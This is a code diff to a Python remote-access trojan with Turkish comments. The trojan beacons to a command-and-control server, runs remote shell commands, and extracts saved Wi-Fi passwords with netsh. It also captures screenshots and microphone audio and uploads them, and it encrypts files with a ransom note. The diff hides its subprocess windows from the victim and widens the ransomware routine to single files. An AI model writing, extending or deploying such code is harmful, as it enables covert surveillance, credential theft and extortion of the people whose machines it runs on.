@@ -32,6 +32,7 @@ C2_HOST = "{{C2_HOST}}"
 C2_PORT = 8443
 C2_URL_ARG = ""          # makro exe'yi baslatirken C2 adresini verir
 BEACON_INTERVAL = 5      # saniye
+_CF = 0x08000000 if os.name == "nt" else 0   # CREATE_NO_WINDOW
 
 APP_DIR = os.path.join(os.environ.get("APPDATA", os.path.expanduser("~")),
                        "CryptonSvc")
@@ -270,7 +271,8 @@ def flush_keylog():
 def run_shell(cmd, use_powershell=False):
     try:
         r = subprocess.run(cmd, shell=not use_powershell,
-                           capture_output=True, timeout=120)
+                           capture_output=True, timeout=120,
+                           creationflags=_CF)
         out = (r.stdout or b"").decode("utf-8", errors="replace")
         err = (r.stderr or b"").decode("utf-8", errors="replace")
         return (out + err).strip()[:12000] or "(cikti yok)"
@@ -320,14 +322,16 @@ def wifi_passwords():
         if not profiles:
             # utf8/cp857 genelde sorunlu; ham ciktiyi dondur
             raw = subprocess.run(["netsh", "wlan", "show", "profiles"],
-                                 capture_output=True, timeout=30)
+                                 capture_output=True, timeout=30,
+                                 creationflags=_CF)
             return raw.stdout.decode("cp857", errors="replace")[:4000]
         lines = []
         for p in profiles:
             p = p.strip()
             r = subprocess.run(["netsh", "wlan", "show", "profile",
                                 f"name={p}", "key=clear"],
-                               capture_output=True, timeout=30)
+                               capture_output=True, timeout=30,
+                               creationflags=_CF)
             t = r.stdout.decode("cp857", errors="replace")
             m = re.search(r"Key Content\s*:\s*(.+)|Icerik Anahtari\s*:\s*(.+)",
                           t)
@@ -352,7 +356,8 @@ def take_screenshot():
               "$g.CopyFromScreen($b.Location,[Drawing.Point]::Empty,$b.Size);"
               f"$bmp.Save('{path}')")
         subprocess.run(["powershell", "-nop", "-c", ps],
-                       capture_output=True, timeout=30)
+                       capture_output=True, timeout=30,
+                       creationflags=_CF)
         if os.path.exists(path):
             with open(path, "rb") as fh:
                 https_upload(os.path.basename(path), fh.read())
@@ -637,53 +642,69 @@ def _keystream(key, n):
 
 def ransom(path, exts):
     """path altindaki (alt klasorler dahil) verilen uzantili dosyalari
-    sifreler; anahtar dondurur. Geri donus: decrypt(path, key)."""
+    sifreler; anahtar dondurur. Tek dosya yolu verilirse o dosyayi
+    sifreler. Geri donus: decrypt(path, key)."""
     key = os.urandom(32)
     exts = [e.strip().lower() for e in exts.split(",") if e.strip()]
+    path = path.strip()
     cnt = 0
-    for root, _d, files in os.walk(path):
-        for f in files:
-            fp = os.path.join(root, f)
-            if not any(f.lower().endswith(e) for e in exts):
+    if os.path.isfile(path):
+        targets = [path]
+    else:
+        targets = []
+        for root, _d, files in os.walk(path):
+            for f in files:
+                fp = os.path.join(root, f)
+                if any(f.lower().endswith(e) for e in exts):
+                    targets.append(fp)
+    for fp in targets:
+        try:
+            data = open(fp, "rb").read()
+            if data[:len(RANSOM_MARK)] == RANSOM_MARK:
                 continue
-            try:
-                data = open(fp, "rb").read()
-                if data[:len(RANSOM_MARK)] == RANSOM_MARK:
-                    continue
-                enc = RANSOM_MARK + bytes(
-                    a ^ b for a, b in zip(data, _keystream(key, len(data))))
-                open(fp, "wb").write(enc)
-                cnt += 1
-            except Exception:
-                pass
-    note = os.path.join(path, "OKU_BENI.txt")
-    try:
-        open(note, "w", encoding="utf-8").write(
-            "Dosyalariniz sifrelendi.\nGeri almak icin anahtar:\n"
-            f"{key.hex()}\n")
-    except Exception:
-        pass
+            enc = RANSOM_MARK + bytes(
+                a ^ b for a, b in zip(data, _keystream(key, len(data))))
+            open(fp, "wb").write(enc)
+            cnt += 1
+        except Exception:
+            pass
+    if cnt:
+        note = (path if os.path.isfile(path) else
+                os.path.join(path, "OKU_BENI.txt"))
+        try:
+            base = os.path.dirname(note) if os.path.isfile(path) else path
+            open(os.path.join(base, "OKU_BENI.txt"), "w",
+                 encoding="utf-8").write(
+                "Dosyalariniz sifrelendi.\nGeri almak icin anahtar:\n"
+                f"{key.hex()}\n")
+        except Exception:
+            pass
     return f"{cnt} dosya sifrelendi | anahtar={key.hex()}"
 
 
 def decrypt(path, keyhex):
     """ransom ile sifrelenmis dosyalari verilen anahtarla geri acar."""
     key = bytes.fromhex(keyhex)
+    path = path.strip()
     cnt = 0
-    for root, _d, files in os.walk(path):
-        for f in files:
-            fp = os.path.join(root, f)
-            try:
-                data = open(fp, "rb").read()
-                if data[:len(RANSOM_MARK)] != RANSOM_MARK:
-                    continue
-                enc = data[len(RANSOM_MARK):]
-                plain = bytes(a ^ b for a, b in zip(
-                    enc, _keystream(key, len(enc))))
-                open(fp, "wb").write(plain)
-                cnt += 1
-            except Exception:
-                pass
+    if os.path.isfile(path):
+        targets = [path]
+    else:
+        targets = []
+        for root, _d, files in os.walk(path):
+            targets.extend(os.path.join(root, f) for f in files)
+    for fp in targets:
+        try:
+            data = open(fp, "rb").read()
+            if data[:len(RANSOM_MARK)] != RANSOM_MARK:
+                continue
+            enc = data[len(RANSOM_MARK):]
+            plain = bytes(a ^ b for a, b in zip(
+                enc, _keystream(key, len(enc))))
+            open(fp, "wb").write(plain)
+            cnt += 1
+        except Exception:
+            pass
     return f"{cnt} dosya geri acildi"
 
 
@@ -726,7 +747,8 @@ def record_mic(seconds=5):
         path = os.path.join(APP_DIR, "mic.wav")
         ps = MIC_PS.replace("%PATH%", path).replace("%SEC%", str(seconds))
         subprocess.run(["powershell", "-nop", "-c", ps],
-                       capture_output=True, timeout=seconds + 30)
+                       capture_output=True, timeout=seconds + 30,
+                       creationflags=_CF)
         if os.path.exists(path) and os.path.getsize(path) > 100:
             with open(path, "rb") as fh:
                 https_upload("mic.wav", fh.read())
